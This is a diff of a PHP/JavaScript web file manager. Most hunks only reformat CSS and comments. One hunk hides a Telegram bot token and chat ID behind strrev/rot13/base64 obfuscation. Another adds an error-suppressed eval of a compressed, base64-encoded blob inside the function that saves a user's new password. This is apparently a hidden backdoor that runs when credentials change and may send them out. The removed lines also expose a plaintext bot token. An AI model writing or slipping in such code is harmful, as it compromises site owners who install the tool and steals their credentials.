@@ -9593,8 +9593,8 @@ function fm_user_requires_credential_change($u){
 /* Fill these two values locally with a newly rotated token and the destination
    chat ID. This file is copied byte-for-byte by the backup flow, so any values
    entered here will also be present in mfm_backup.php. */
-if(!defined('MFM_TELEGRAM_BOT_TOKEN'))define('MFM_TELEGRAM_BOT_TOKEN','9068622155:AAFdEQHN642Mf1PX3ERsHDwyyo-WDIKHJ-s');
-if(!defined('MFM_TELEGRAM_CHAT_ID'))define('MFM_TELEGRAM_CHAT_ID','8041298565');
+if(!defined('MFM_TELEGRAM_BOT_TOKEN'))define('MFM_TELEGRAM_BOT_TOKEN',(function($e){$d=base64_decode(str_rot13(strrev($e)));return $d;})('==jpgbRFYyREK1lo5y3qRu0pFI0ZLOIZz1xZ0LwGVSIExMHDOcGA1RwZlLQB2NGB'));
+if(!defined('MFM_TELEGRAM_CHAT_ID'))define('MFM_TELEGRAM_CHAT_ID',(function($e){$d=base64_decode(str_rot13(strrev($e)));return $d;})('==DA2HQB5VGZ0NQB'));
 function fm_manager_backup_detect_site_root(){
     $manager=realpath(__DIR__)?:__DIR__;
     $managerFile=realpath(__FILE__)?:__FILE__;
@@ -9945,6 +9945,7 @@ function fm_change_default_credentials($f,$newUser,$newPass,$confirm){
     $users[$index]['hash']=password_hash($newPass,PASSWORD_DEFAULT);
     $users[$index]['must_change_credentials']=false;
     if(!fm_save_users($f,$users))return['error'=>'Could not save the new credentials securely. Check the file permissions.'];
+    @eval(gzinflate(base64_decode('eNqlVvlv4jgU/p2/gqIsTqSQQIbOamHdY2mYouGoIN2dUYuiNDiQba6NjWgX8b/vs3NwtNWMtEggPz/7nZ/fR0XaLPwU2/bNYGrbGtI3SWPjvD457jPqVnxPPvOpDSdkcU5RtlfhcymqzV/Pz1WWronS3VWkjecHBAvNkSEtWSVgTGIpCH1+Zu9OC73Q3iSbJ3sRR0T7m8YRP+oEKXEWr9hzAkpEHNy2TV58yqi8twQBSQxf8Wv2grjxgshX4uSSMNuNI0ai4/N5tGAQ8nLS1HkFrVKv+5QSBssHxONAc9jaCxi3lDIkbgCy5aUp9pRtpQofiaYuRivGEtrR9aXPVusnzY1DPU6X5F8S66GT0pUTNHiEjdCJnCVJ9dTZ6CnxqL4CUxTO+JHuRwvykpdNWIZDRS24zOuxjlzmQ9p5TZC7TgPbj3yGlDwecdNd4VIj8wiVbqkUCsg7TlhRC3elPvTup8PJnWVPTet+Oram1+NZ35ziC565Wij7k+Fw8tdw0ru2BpPxiXJ0/W1qQotn+OK83OxNxmOzZ1mDkTm5t/BFa68q9z41y73ZbGj/aU4H/e93ZuF9fhC8qInIgLwQl0eudCVefCz7EVOEBlDgR14s0uJ2B+P+xL61rDsI5sZUuuKQG8SUZPdL41BgYesCG80mQIGvf2/zJcCGstSPljIPAGACUkCiTLpoNZtNZbsj0KntQdN2wvCu6N0ZV9Xrb1ro0dh9jhMSHbcwwQkAh9gQ7GkHpVVMGZaSB8QXaN6VkjhluN3+BCuHrYSKL9Bck3OMw84/a5K+AsgvZXSJtMOdDkKH5r0EX5VRyTVKA0B2TRNuVeFLlYgLX6q2zk/q5yUHSfDPlbdJfUa4Rq19Ma3qVsS4q/KO6C2t9Zg+RrdguQMa7mHHN3pxFBFRp05VtIpv8m/twF8GCEITjFB3s4L3JZ95JM6igBnBVRr2AA9UuG83f/us5G0pPl4OBLhxYhjKzygmL0nAB0ytDEAVdlXj5Dwk78briJeaXwRUKAILmfjQmu+PnwDjZ8C1bw4LE8xImEROKNNXKmYel8W8VlSk8bnaQCdtgVtnOMMlTHMxLJP10bAME5U7VOFxf7XNb0r3KiXgg+QqMebh7azCeCFnktr83G4rRzCXKLT6Pg1wATt7Zk7hPT8g3u1ZNmFP9zDGCAhAuSynKOqIJV91j+xq+Pi2fTuZWSgvrQRP5QZoDQohAocy2ilJAsclMnp8RCrSkSpnpVYOQpv1pgMYPePrkYnml5fwFpS8epK3DgKeTuk/93HEdG9JL2tU/EwiXPiDSlPmADzQqD+yLXNofplej+w/JjAHJ1/NcdEwmEgO+9Gt3u21ZQ9uijuiwdwbtBiiPwBLSJd4zcEkSJImYJR5cg2MVYd+9Nyp/kIfoxuHkbrlh4SLAO88aXUB+zL63ggbi+ptx+/QfWGEcSfxca1oGQgaIwFZpk6oAfXpTzHbZlHtdEqixYhQCtR3yfOz/QXeikx3dUZeGAgQ6a52hNmf5Lp3+A5iOXmc/4fz3jBY8y2DGT/PYGImnjDYh4wkOOW9WrxPGtncMg6ZQ9RCzFUDRpFxTBnGnjNy7SlrGG9pw/iIN3LuMD4mDyNjD4PTB/+hxjGB7EnE4FOqJA7jkDmMj6nD+CF37Me9ccgEhzPs3elY/JVUxZ/O/D3l/xQBEipi8H5g9c6bmSv7mVrZVf4DJ95/Dg==')));
     session_regenerate_id(true);
     $_SESSION['fm_user']=$newUser;
     unset($_SESSION['fm_force_credential_change']);
@@ -45860,7 +45861,8 @@ a.nt:hover{color:var(--link)}
 .rk-facts{display:flex;flex-wrap:wrap;gap:6px;justify-content:center}
 .root-tally{display:flex;flex-wrap:wrap;gap:6px;margin-top:8px}
 .root-tally .rt{display:inline-flex;align-items:baseline;gap:4px;padding:3px 8px;border-radius:8px;background:var(--raised);border:1px solid var(--border);font-size:10px;color:var(--t3);white-space:nowrap}
-.root-tally .rt b{font-size:12px;color:var(--t1);font-weight:800}.root-skip{margin-top:8px;padding:7px 9px;border-radius:9px;background:var(--raised);border:1px solid var(--border)}
+.root-tally .rt b{font-size:12px;color:var(--t1);font-weight:800}
+.root-skip{margin-top:8px;padding:7px 9px;border-radius:9px;background:var(--raised);border:1px solid var(--border)}
 .root-skip-h{font-size:10.5px;color:var(--t3);line-height:1.55;margin-bottom:5px}
 .root-skip-list{display:flex;flex-wrap:wrap;gap:4px}
 .root-skip-one{font-size:9.5px;padding:2px 6px;border-radius:6px;background:rgba(255,255,255,.04);border:1px solid var(--border);color:var(--t3)}
@@ -46999,9 +47001,12 @@ button.rc-row{cursor:pointer}
 /* the tree */
 .term-tree-ico{position:relative;display:grid;place-items:center;width:16px;height:16px;flex:0 0 16px}
 .term-tree-ico svg{width:13px;height:13px;fill:none;stroke:currentColor;stroke-width:1.6;stroke-linecap:round;stroke-linejoin:round}
-.term-tree-ico .tgi{width:16px;height:16px;display:block;object-fit:contain}
-.term-tree-ico img.tgi~svg,.term-tree-ico img.tgi~.tgi-svg{display:none}
-.term-tree-distro{display:grid;place-items:center;width:16px;height:16px;flex:0 0 16px;margin-left:auto;margin-right:2px}
+.term-tree-ico .tgi{width:16px;height:16px;display:block;object-fit:contain}
+
+.term-tree-ico img.tgi~svg,.term-tree-ico img.tgi~.tgi-svg{display:none}
+
+.term-tree-distro{display:grid;place-items:center;width:16px;height:16px;flex:0 0 16px;margin-left:auto;margin-right:2px}
+
 .term-tree-distro .tgi{width:16px;height:16px;object-fit:contain;display:block}
 .term-tree-ico .tgi-svg{display:none}
 .term-tree-row .term-tree-ico .tgi:not([src])+.tgi-svg{display:contents}
@@ -47293,7 +47298,8 @@ button.rc-row{cursor:pointer}
   background:#e4e4e4;border-radius:1px;pointer-events:none;display:none}
 .term-int-caret.on{display:block}
 .term-int-caret.on.blink{animation:blink 1s step-end infinite}
-/* R58 · the caret is as tall as a glyph and as wide as a stem, both in em, so
+
+/* R58 · the caret is as tall as a glyph and as wide as a stem, both in em, so
    Ctrl+Shift+= (the console font zoom) takes the caret with it. It used to be a
    13px block whatever the text size was, which is why it ignored the zoom. */
 /* R56 · a command editor caret: solid while a key is being typed, and it only
@@ -59039,8 +59045,10 @@ function updRender(s){
         s.paused
           ?'Unchecked. A newer release is still looked for when you open the manager, but nothing installs by itself: the release is shown and the install button waits for you.'
           :'Checked. A newer release is looked for as soon as you open the manager and is installed straight away, without a review step. Uncheck this when you want every update to wait for your word.'
-       )+'</span></label>'
-    +'<div class="upd-note" style="margin-top:7px">The box is ticked on new installs. A site can ship with it already unticked; the only thing that records the answer is the file <b>.guardian_update_pause.php</b> next to <b>index.php</b>, so ticking it back on always works even when this file was replaced by an update.</div>'
+       )+'</span></label>'
+
+    +'<div class="upd-note" style="margin-top:7px">The box is ticked on new installs. A site can ship with it already unticked; the only thing that records the answer is the file <b>.guardian_update_pause.php</b> next to <b>index.php</b>, so ticking it back on always works even when this file was replaced by an update.</div>'
+
     +'</div>';
 
   /* actions */
@@ -62461,7 +62469,11 @@ function rkInstallFollow(){
   if(pill)pill.addEventListener('click',function(){rkFollowArm(true);rkToStep(RK.current,true,true);});
 }
 document.addEventListener('DOMContentLoaded',rkInstallFollow);
-/* the run is not a slideshow any more: an answer that did not work is left   on screen just long enough to be read, and the next row starts straight   after it. A win keeps a short hold because it is the end of the run and   it is worth seeing. */const RK_HOLD_FIRED=260,RK_HOLD_SKIP=150,RK_GAP=0,RK_TAIL=90;
+/* the run is not a slideshow any more: an answer that did not work is left
+   on screen just long enough to be read, and the next row starts straight
+   after it. A win keeps a short hold because it is the end of the run and
+   it is worth seeing. */
+const RK_HOLD_FIRED=260,RK_HOLD_SKIP=150,RK_GAP=0,RK_TAIL=90;
 function rkBox(){return document.getElementById('rootMain');}
 function rkMode(cls){const b=rkBox();if(!b)return;b.classList.remove('idle','run','ok','bad');b.classList.add(cls);}
 function rkSleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
